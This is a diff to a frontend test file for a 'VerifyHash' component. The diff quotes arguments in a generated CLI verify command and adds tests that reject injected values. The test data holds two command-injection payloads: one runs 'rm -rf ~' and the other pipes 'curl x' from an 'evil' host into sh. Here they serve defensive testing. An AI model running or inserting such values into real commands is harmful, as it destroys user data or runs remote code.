@@ -109,7 +109,7 @@ describe("VerifyHash", () => {
     expect(document.querySelector("[data-staged]")).toBeNull();
     const cli = screen.getByLabelText("Chain check · CLI", { selector: "pre" });
     expect(cli.textContent).toBe(
-      `QS_NETWORK=${base.network} uvx --from "git+https://github.com/1fakhri/quantsnare#subdirectory=subnet" quantsnare verify --round 1 --validator ${base.validatorSs58}`,
+      `QS_NETWORK='${base.network}' uvx --from "git+https://github.com/1fakhri/quantsnare#subdirectory=subnet" quantsnare verify --round '1' --validator '${base.validatorSs58}'`,
     );
   });
 
@@ -124,13 +124,24 @@ describe("VerifyHash", () => {
   it("the staged CLI is read-only on the local chain (no Copy, STAGED, turns on with testnet); Copy verify command copies the runnable curl check (M12 + C5)", () => {
     render(<VerifyHash {...base} network="ws://chain:9944" committedHash={roundFixture.plan_hash} source={{ planCanonical: null, plan }} hashCheck="curl -s https://x/data/rounds/1.json | python3 -c ..." />);
     const staged = document.querySelector("[data-staged]")!;
-    expect(staged.textContent).toContain("quantsnare verify --round 1");
+    expect(staged.textContent).toContain("quantsnare verify --round '1'");
     expect(staged.textContent).toContain("STAGED");
     expect(staged.textContent).toContain("Turns on with the testnet deploy");
     expect(staged.querySelector("button")).toBeNull();
     const copy = screen.getByRole("button", { name: "Copy verify command" });
     expect(copy.closest("div.rounded-panel")!.textContent).toContain("curl -s https://x/data/rounds/1.json");
     expect(screen.getAllByRole("button", { name: /copy/i })).toHaveLength(1);
+  });
+
+  it.each([
+    ["a malicious validator key", { validatorSs58: 'x"; rm -rf ~; echo "' }],
+    ["a network from the document that isn't test, finney or local", { network: "ws://evil:9944; curl x|sh" }],
+  ])("%s: no command to copy, a short notice instead", (_name, over) => {
+    render(<VerifyHash {...base} {...over} committedHash={roundFixture.plan_hash} source={{ planCanonical: null, plan }} />);
+    expect(screen.getByText(/No CLI command is shown/)).toBeTruthy();
+    expect(screen.queryByLabelText(/Chain check · CLI/, { selector: "pre" })).toBeNull();
+    expect(screen.queryByRole("button", { name: "Copy CLI command" })).toBeNull();
+    expect(document.body.textContent).not.toMatch(/rm -rf|curl x/);
   });
 
   it("after a run the button turns ghost and says what happened, and when", async () => {
